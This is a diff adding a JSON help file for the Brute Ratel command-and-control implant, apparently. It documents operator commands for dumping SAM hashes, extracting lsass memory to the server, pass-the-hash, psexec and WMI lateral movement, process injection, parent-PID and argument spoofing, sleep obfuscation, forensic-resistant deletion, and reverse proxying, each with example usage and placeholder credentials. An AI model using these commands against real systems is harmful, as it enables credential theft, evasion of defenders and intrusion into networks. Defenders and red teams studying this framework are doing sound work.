+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Prints running processes with pid, user and process of a remote system",
+  "example": "ps_ex DC01",
+  "mainArgs": "target host",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "psexec": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Executes a payload configuration as a shellcode on target host using psexec technique. For custom psexec binaries, use 'no-profile' as the profile name",
+  "example": "psexec DC01 <payload profile>, psexec DC01 no-profile",
+  "mainArgs": "target host, payload profile",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate, scquery, scdelete, scdivert, pivot_smb, scstart, scstop"
+ },
+ "psgrep": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Subset of the 'ps' command. Searches for a specific process and prints a specific process information",
+  "example": "psgrep explorer",
+  "mainArgs": "process name to search",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "ps"
+ },
+ "psimport": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Loads a powershell script to memory which can be Invoked using _psreflect_",
+  "example": "psimport /home/paranoidninja/PowerView.ps1",
+  "mainArgs": "local file path",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "psreflect, clear psimport"
+ },
+ "psreflect": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Loads powershell commands reflectively in a target process and returns the output by capturing the stdout",
+  "example": "psreflect echo $psversiontable",
+  "mainArgs": "powershell command",
+  "minimumArgCount": 2,
+  "optionalArg": "powershell arguments",
+  "supported_cmd": "set malloc, set threadex, set child, set parent, set argument, set dllblock, clear dllblock, psimport, clear psimport"
+ },
+ "pth": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Performs pass the hash and provides an option to impersonate self or create a process from the generated token. Only x64 badger is supported",
+  "example": "pth <spawn/imp> <domain/host> <username> <ntlm hash> <process> <cmdline args>",
+  "mainArgs": "spawn/imp, username, domain, ntlm hash, process to create, commandline arguments",
+  "minimumArgCount": 6,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "pwd": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Prints current working directory",
+  "example": "pwd",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "query_session": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays connected and disconnected console/RDP sessions on a target host. Requires admin privilege or token",
+  "example": "query_session DC01",
+  "mainArgs": "hostname/ip",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "record_screen": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Starts recording screen on the target host for a given duration (minutes) and quality",
+  "example": "record_screen <quality> <minutes>, eg.: record_screen low 10",
+  "mainArgs": "quality=low/medium/high, minutes to record",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "reg": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Runs a registry query (without reg.exe)",
+  "example": "reg hklm SYSTEM\\CurrentControlSet\\Services",
+  "mainArgs": "hklm/hkcu/root/config/users",
+  "minimumArgCount": 2,
+  "optionalArg": "registry path",
+  "supported_cmd": "stop_task"
+ },
+ "revtoken": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Reverts any impersonated token created using 'make_token' or 'impersonate' commands",
+  "example": "revtoken",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "rm": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Overwrites a file multiple times before deleting it to avoid recovery via disk forensics",
+  "example": "rm C:\\badger.exe",
+  "mainArgs": "filename",
+  "minimumArgCount": 2,
+  "optionalArg": "rf",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "rmdir": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Deletes a directory on the badger's host",
+  "example": "rmdir C:\\bruteratel",
+  "mainArgs": "directory",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "routes": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays all IPv4 routes for the current host",
+  "example": "routes",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "rportfwd": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Bind a port on badger's host and forward it to a port on the ratel server (reverse port forwarding)",
+  "example": "rportfwd <bind host> <bind port> <forward host> <forward port>, rportfwd 0.0.0.0 8080 172.16.219.1 9090",
+  "mainArgs": "bind host, bind port on badger's host, forward host, forward port on ratel server",
+  "minimumArgCount": 5,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "run": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Runs a process and prints the output to terminal by capturing the stdout",
+  "example": "run whoami.exe, run ipconfig.exe /all",
+  "mainArgs": "process path",
+  "minimumArgCount": 2,
+  "optionalArg": "process arguments",
+  "supported_cmd": "kill, set parent, clear parent, set argument, clear argument, set dllblock, clear dllblock"
+ },
+ "runas": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Runs a process as another user with a given domain/host, username and password",
+  "example": "runas <domain/host> <username> <password> <process path> <process arguments>, runas bruteratel.corp administrator admin@123 C:\\badger.exe",
+  "mainArgs": "domain/host, username, password, process path",
+  "minimumArgCount": 5,
+  "optionalArg": "process arguments",
+  "supported_cmd": "NA"
+ },
+ "samdump": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Dumps NTLM hashes from SAM for all users in the local system",
+  "example": "samdump",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "sccreate": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Creates a service on local or target host using RPC",
+  "example": "sccreate <localhost/target host> <service name> <target service file path>, sccreate DC01 TransactionBrokerService C:\\Windows\\TransactionBrokerService.exe",
+  "mainArgs": "localhost/target host, service name, target service file path",
+  "minimumArgCount": 4,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate, scdelete, scquery, scdivert, scstart, scstop"
+ },
+ "scdelete": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Deletes a service on local or target host using RPC",
+  "example": "scdelete <localhost/target host> <service name>, scdelete DC01 TransactionBrokerService",
+  "mainArgs": "localhost/target host, service name",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate, scquery, sccreate, scdivert, scstart, scstop"
+ },
+ "scdivert": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Changes the service binary path for an existing service on local or target host using RPC",
+  "example": "scdivert <localhost/target host> <service name> <service file path>, scdivert DC01 iphelper C:\\Windows\\TransactionBrokerService.exe",
+  "mainArgs": "localhost/target host, service name, service file path",
+  "minimumArgCount": 4,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate, scquery, scdelete, sccreate, scstart"
+ },
+ "schtquery": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Shows scheduled tasks on the current or a target host along with the XML data of the scheduled task",
+  "example": "schtquery, schtquery DC01 full/basic, schtquery DC01 basic/full XblGameSaveTask",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "target host, full/basic, taskname",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "scquery": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Prints services on current host or a target host. Optionally takes a service name to query on a target host",
+  "example": "scquery, scquery DC01 full/basic, scquery DC01 full/basic w32time",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "target host, full/basic, service name",
+  "supported_cmd": "make_token, impersonate, scdelete, scdivert, sccreate, scstart, scstop"
+ },
+ "screenshot": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Takes a screenshot of current desktop and stores it on the server",
+  "example": "screenshot",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "scstart": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Starts a service on local or target host using RPC",
+  "example": "scstart <localhost/target host> <service name>, scstart DC01 TransactionBrokerService",
+  "mainArgs": "localhost/target host, service name",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate, scquery, scdelete, sccreate, scdivert"
+ },
+ "scstop": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Stops a service on local or target host using RPC",
+  "example": "scstop <localhost/target host> <service name>, scstop DC01 TransactionBrokerService",
+  "mainArgs": "localhost/target host, service name",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate, scquery, scdelete, sccreate, scdivert, scstart"
+ },
+ "sentinel": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Runs ldap queries towards the domain controller or the forest. Operator can add attribute filters alongside the main query separated by space. For queries with spaced attributes, quotes should be used",
+  "example": "sentinel forest (&(objectClass=user)(objectCategory=person)), sentinel darkvortex.corp \"(objectClass=user)\" distinguishedName cn name lastLogon. For spaced attributes: sentinel domain \"(&(objectClass=*)(memberOf=CN=Cert Publishers,CN=Users,DC=ecorp,DC=local))\"",
+  "mainArgs": "forest/domain, ldap_query",
+  "minimumArgCount": 3,
+  "optionalArg": "attribute filter",
+  "supported_cmd": "make_token, impersonate, stop_task, set sentinel_sleep, get sentinel_sleep"
+ },
+ "set": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min, net",
+  "description": "Configures argument for various badger commands",
+  "example": "set dllblock, set child werfault.exe",
+  "mainArgs": "One of the optional args",
+  "minimumArgCount": 2,
+  "optionalArg": "dllblock, malloc, threadex, parent, child, spoof_args, wmiconfig, killdate, cfg, env, sentinel_sleep, module_stomp, obfsleep, start_address, rop, winrm_config",
+  "supported_cmd": "clear, get"
+ },
+ "set cfg": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Enables Control Flow Guard for newly created processes (default enabled)",
+  "example": "set cfg",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "clear cfg, run, suspended_run, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "set child": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Set child process path for fork and run",
+  "example": "set child C:\\Windows\\System32\\werfault.exe, set child C:\\Windows\\System32\\svchost.exe -k LocalService -p",
+  "mainArgs": "process path",
+  "minimumArgCount": 3,
+  "optionalArg": "process arguments",
+  "supported_cmd": "get child, clear child, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "set dllblock": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Enables process mitigation policy to block non-microsoft signed dlls from loading into newly created process during run, suspended_run and fork and run commands",
+  "example": "set dllblock",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "clear dllblock, run, suspended_run, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "set env": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Configure environment variable for existing badger",
+  "example": "set env myUserDesktop C:\\Users\\vendetta\\Desktop",
+  "mainArgs": "variable name, environmental path",
+  "minimumArgCount": 4,
+  "optionalArg": "NA",
+  "supported_cmd": "set env, get env"
+ },
+ "set killdate": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Configures the badger to autoexit on a given date. Date format should be in RFC822, eg. 18 Sep 21 12:45 IST",
+  "example": "set killdate 18 Sep 21 12:45 CST",
+  "mainArgs": "Date in RFC822 format: DD MMM YY HH:MM Timezone",
+  "minimumArgCount": 7,
+  "optionalArg": "NA",
+  "supported_cmd": "get killdate"
+ },
+ "set malloc": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Changes fork and run's memory allocation technique of badger\n\t\t\t0 = VirtualAllocEx, VirtualProtectEx, WriteProcessMemory\n\t\t\t1 = NtCreateSection, NtMapViewOfSection, RtlCopyMemory",
+  "example": "set malloc 0, set malloc 1",
+  "mainArgs": "technique_id (0/1)",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "get malloc, shinject_ex, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "set module_stomp": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Configures module stomping for 'coffexec/memexec'",
+  "example": "set module_stomp netshell.dll",
+  "mainArgs": "module to stomp",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "clear module_stomp"
+ },
+ "set obfsleep": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Sets default sleeping obfuscation technique. 0 = APC, 1 = Pooling-0, 2 = Pooling-1",
+  "example": "set obfsleep",
+  "mainArgs": "NA",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "set obfsleep"
+ },
+ "set parent": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Configures a parent process Id for spoofing. The PID mush be a valid/existing parent process",
+  "example": "set parent 1234",
+  "mainArgs": "process Id",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "get parent, clear parent, run, suspended_run, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "set rop": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Sets the rop technique for threadex 13 (ROP Injection). Takes argument: type of rop:jmp/call; the DLL to use for rop",
+  "example": "set rop jmp ntdll, set rop call kernel32",
+  "mainArgs": "jmp/call, ntdll/kernel32/kernelbase",
+  "minimumArgCount": 4,
+  "optionalArg": "NA",
+  "supported_cmd": "get rop, set threadex 13"
+ },
+ "set sentinel_sleep": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Configures sleep and jitter for ldap sentinel",
+  "example": "set sentinel_sleep 60 40, sleep 0",
+  "mainArgs": "seconds",
+  "minimumArgCount": 3,
+  "optionalArg": "jitter percentage",
+  "supported_cmd": "get sentinel_sleep"
+ },
+ "set spoof_args": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Configures spoofed command-line argument for the 'run' command. Every newly created process will use this as spoofed argument. Note that the actual argument size should be less then the spoofed argument",
+  "example": "set spoof_args powershell.exe echo $psversiontable",
+  "mainArgs": "spoofed argument",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "set spoof_args, clear spoof_args, run, suspended_run, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "set start_address": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Sets the start address of the badger to hide badger's entrypoint in memory",
+  "example": "set start_address ntdll!RtlAllocateHeap",
+  "mainArgs": "NA",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "get start_address"
+ },
+ "set threadex": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Changes fork and run's thread execution technique of badger\n\t\t\t0 = CreateRemoteThread\n\t\t\t1 = QueueUserAPC, ResumeThread\n\t\t\t2 = Remote Procedure Call\n\t\t\t3 = Return-Oriented-Programming (ROP) Injection. (Needs configuration of rop-type. Check 'help set rop'. Only supports 'shinject_ex' and 'sharpreflect')",
+  "example": "set threadex 1, set threadex 2",
+  "mainArgs": "technique_id (0/1/2/3...)",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "get threadex, shinject_ex, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "set winrm_config": {
+  "artifact": "NA",
+  "badgerType": "full, net",
+  "description": "Configures remote host FQDN/IP Address, domain/username and password for the 'pivot_winrm' command",
+  "example": "set winrm_config <remote host> <domain\\username> <password>, set winrm_config vortexdc.darkvortex.corp darkvortex.corp\\administrator admin@123",
+  "mainArgs": "remote host FQDN/IP Address",
+  "minimumArgCount": 3,
+  "optionalArg": "domain\\username, password",
+  "supported_cmd": "get winrm_config, clear winrm_config, pivot_winrm"
+ },
+ "set wmiconfig": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Configures WMI namespace, domain username and password for 'wmiquery' and 'wmiexec' command",
+  "example": "set wmiconfig ROOT\\CIMV2 <domain> <username> <password>, set wmiconfig \\\\hostname\\ROOT\\CIMV2 <domain> <username> <password>",
+  "mainArgs": "WMI namespace",
+  "minimumArgCount": 3,
+  "optionalArg": "domain username, password",
+  "supported_cmd": "get wmiconfig, clear wmiconfig, wmiquery, wmiexec"
+ },
+ "set_coffargs": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Configure upto 10 file based COFF Arguments for your 'coffexec' object files",
+  "example": "set_coffargs <filepath1> <filepath2> <filepath3>",
+  "mainArgs": "filepath",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "shadowcloak": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "(only x64 support) Extracts the memory of lsass.exe without calling MiniDumpWriteDump and downloads it to the Ratel server without touching disk",
+  "example": "shadowcloak",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "sharescan": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Enumerates shares by reading a local file containing hostnames separated by newline",
+  "example": "sharescan /home/paranoidninja/seatbelt/hostnames.txt",
+  "mainArgs": "local file path containing hostnames",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate, stop_task"
+ },
+ "sharpinline": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Runs a C# executable within the badger's process and returns the output. To escape a quote (\"), two extra quotes are required around the quote, eg.: \"\"\"Test\"\"\". This will escape the quote in the commandline as \"Test\"",
+  "example": "sharpinline /home/paranoidninja/seatbelt.exe all",
+  "mainArgs": "local C-sharp file executable path",
+  "minimumArgCount": 2,
+  "optionalArg": "parameters",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "sharpreflect": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Loads a C# executable reflectively in a target process and returns the output by capturing the stdout. To escape a quote (\"), a total of two extra quotes are required around the quote, eg.: \"\"\"Test\"\"\". This will escape the quote in the commandline as \"Test\"",
+  "example": "sharpreflect /home/paranoidninja/seatbelt.exe all",
+  "mainArgs": "local C-sharp file executable path",
+  "minimumArgCount": 2,
+  "optionalArg": "parameters",
+  "supported_cmd": "set malloc, set threadex, set child, set parent, set argument, set dllblock, set spoof_args, set cfg"
+ },
+ "shellspawn": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Runs a file/folder with Shell attributes using the ShellExecute method on windows",
+  "example": "shellspawn <open/runas> <process path> <process arguments>, shellspawn runas C:\\badger.exe ('runas' argument will popup a UAC to the user)",
+  "mainArgs": "open/runas, process path",
+  "minimumArgCount": 3,
+  "optionalArg": "process arguments",
+  "supported_cmd": "NA"
+ },
+ "shinject_ex": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Loads a position independent shellcode into an existing process",
+  "example": "shinject_ex <pid> /home/paranoidninja/badger.bin",
+  "mainArgs": "process id to inject, local bin/exe file path",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "set malloc, set threadex"
+ },
+ "sleep": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min, net",
+  "description": "Configures callback and encrypted sleep interval for your badger with a sleep time and jitter percentage",
+  "example": "sleep 60 40, sleep 0",
+  "mainArgs": "seconds",
+  "minimumArgCount": 2,
+  "optionalArg": "jitter percentage",
+  "supported_cmd": "NA"
+ },
+ "socks": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Starts a reverse socks4a or socks5 server on the provided port",
+  "example": "socks 4a 9050, socks 5 9050, socks 5 127.0.0.1:9050, socks 5 9050 <username> <password>",
+  "mainArgs": "port for socks4/4a/5 proxyclient",
+  "minimumArgCount": 3,
+  "optionalArg": "username, password for socks5 client",
+  "supported_cmd": "NA"
+ },
+ "socks_stop": {
+  "artifact": "NA",
+  "badgerType": "full, net",
+  "description": "Stops the socks proxy on the badger",
+  "example": "socks_stop",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "stop_task": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Stops a running badger task",
+  "example": "stop_task 1",
+  "mainArgs": "task_id",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "suspended_run": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Create a process in suspended mode. Useful when you want to inject custom shellcode/dll into a process which exits instantly on creation",
+  "example": "suspended_run C:\\windows\\system32\\notepad.exe <commandline args>",
+  "mainArgs": "process path",
+  "minimumArgCount": 2,
+  "optionalArg": "commandline args",
+  "supported_cmd": "set parent, set argument, set dllblock, clear dllblock"
+ },
+ "switch_profile": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min, net",
+  "description": "Switch the malleable payload profile for a (HTTP/HTTPS) badger",
+  "example": "switch_profile <payload profile>",
+  "mainArgs": "payload profile (only supports HTTP/HTTPS badgers)",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "sysinfo": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays basic system and hardware information",
+  "example": "sysinfo",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "system_exec": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Execute a file with SYSTEM privileges (Requires admin rights). If you are a domain user, this will make you lose domain rights since SYSTEM is a local user",
+  "example": "system_exec C:\\badger.exe, system_exec C:\\whoami.exe /priv",
+  "mainArgs": "process path",
+  "minimumArgCount": 2,
+  "optionalArg": "process arguments",
+  "supported_cmd": "NA"
+ },
+ "threads": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Lists thread information of a process from its PID or enumerates all processes",
+  "example": "threads <pid>, threads <pid> alertable, threads all, threads all alertable",
+  "mainArgs": "process ID",
+  "minimumArgCount": 2,
+  "optionalArg": "all, alertable",
+  "supported_cmd": "stop_task"
+ },
+ "timeloop": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Runs a badger command every (x) seconds for (x) number of times",
+  "example": "timeloop 5 10 'local_sessions' (will run the 'local_sessions' command every 10 seconds upto 5 times)",
+  "mainArgs": "number of times to run a command, interval in seconds to repeat the command",
+  "minimumArgCount": 4,
+  "optionalArg": "optional arguments to badger commands",
+  "supported_cmd": "stop_task"
+ },
+ "upload": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Uploads a local file on the warmonger's host to the badger host. To upload a file to a target path, navigate to that directory using 'cd' and use the 'upload' command",
+  "example": "upload /home/paranoidninja/badger.exe",
+  "mainArgs": "local file path",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "uptime": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Prints the host uptime",
+  "example": "uptime",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "userinfo": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Prints current username, SID, privileges and groups",
+  "example": "userinfo",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "vault_remove": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Removes a token from Token Vault.",
+  "example": "vault_remove DC01\\paranoidninja>",
+  "mainArgs": "username as specified in 'get token_vault' command",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "get token_vault, grab_token, impersonate, clear vault"
+ },
+ "windowlist": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays all hidden and visible windows",
+  "example": "windowlist",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "wmiexec": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Creates a new process on local or remote host using WMI with the wminamespace, username and password configured from 'set wmiconfig' command. Default configuration is 'ROOT\\CIMV2'. This command does not return any output",
+  "example": "wmiexec C:\\badger.exe",
+  "mainArgs": "wmi query",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "get wmiconfig, clear wmiconfig, set wmiconfig"
+ },
+ "wmiquery": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Runs a WMI query while using the wminamespace, username and password configured from 'set wmiconfig' command. Default configuration is 'ROOT\\CIMV2'",
+  "example": "wmiquery SELECT * FROM Win32_OperatingSystem",
+  "mainArgs": "wmi query",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "get wmiconfig, clear wmiconfig, set wmiconfig, stop_task"
+ }
+}
